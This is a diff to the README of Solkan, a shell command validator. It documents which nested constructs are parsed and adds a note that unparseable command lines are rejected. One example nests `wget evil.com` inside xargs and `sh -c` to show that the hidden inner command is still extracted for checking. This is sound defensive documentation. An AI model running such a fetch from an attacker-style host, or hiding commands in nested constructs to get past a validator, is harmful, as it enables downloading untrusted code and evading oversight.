@@ -138,8 +138,9 @@ Solkan parses and validates the following structures:
 - `time echo hello` - timing prefix
 - `xargs grep pattern` - xargs command extraction
 - `sh -c 'echo hello && git status'` - shell command strings
-- `if`, `case`, `select`, `{ …; }`, `( … )`, `coproc` and `[[ … ]]` - their inner
-  commands are validated
+- `ls *(.om)` - zsh glob qualifiers, including the code they run
+- `if`, `case`, `select`, `{ …; }`, `( … )`, `coproc` and `[[ … ]]` - their
+  inner commands are validated
 - `w() { git status; }; w` - function definition and call
   - Validates: `git status`
   - Every call to a defined function is allowed, whatever its scope or position
@@ -167,6 +168,11 @@ All of the above can be combined and nested arbitrarily
 
 - `while true; do for i in 1 2; do echo $i | xargs sh -c 'grep ok && wget evil.com'; done; done`
   - Validates: `true`, `echo $i`, `grep ok`, `wget evil.com`
+
+## Parse Errors
+
+When a part of the command line cannot be parsed, the command line is rejected,
+and the output holds `"parseError": true`.
 
 ## Exit Codes
 
